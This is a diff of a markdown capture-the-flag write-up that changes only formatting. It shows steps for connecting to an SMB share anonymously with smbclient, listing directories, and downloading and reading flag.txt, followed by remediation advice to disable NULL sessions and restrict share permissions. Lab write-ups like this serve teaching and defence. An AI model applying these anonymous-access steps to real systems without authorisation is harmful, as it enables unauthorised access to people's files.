@@ -44,20 +44,20 @@ smbclient //<TARGET_IP>/WorkShares -N
 Inside the SMB interactive shell:
 
 1.List contents of directories:
-  'ls'
+  `ls`
 Navigate into folders (e.g., James.P or Amy.J) and locate the flag file (flag.txt).
 
 Download the flag to the local attacking machine:
-  'get flag.txt'
+  `get flag.txt`
   
 Exit the SMB shell:
-  'exit'
+  `exit`
   
 ### 4.Reading the Flag:
 Display the flag contents locally:
-  'cat flag.txt'
+  `cat flag.txt`
 
 🛡️ Remediation & Key Takeaways
-Disable Anonymous Access: Restrict NULL sessions by configuring SMB to enforce mandatory authentication.
+**Disable Anonymous Access: Restrict NULL sessions by configuring SMB to enforce mandatory authentication.**
 
-Access Control: Ensure sensitive shares have strict NTFS and Share permissions, avoiding public or anonymous access to internal user directories.
+**Access Control: Ensure sensitive shares have strict NTFS and Share permissions, avoiding public or anonymous access to internal user directories.**
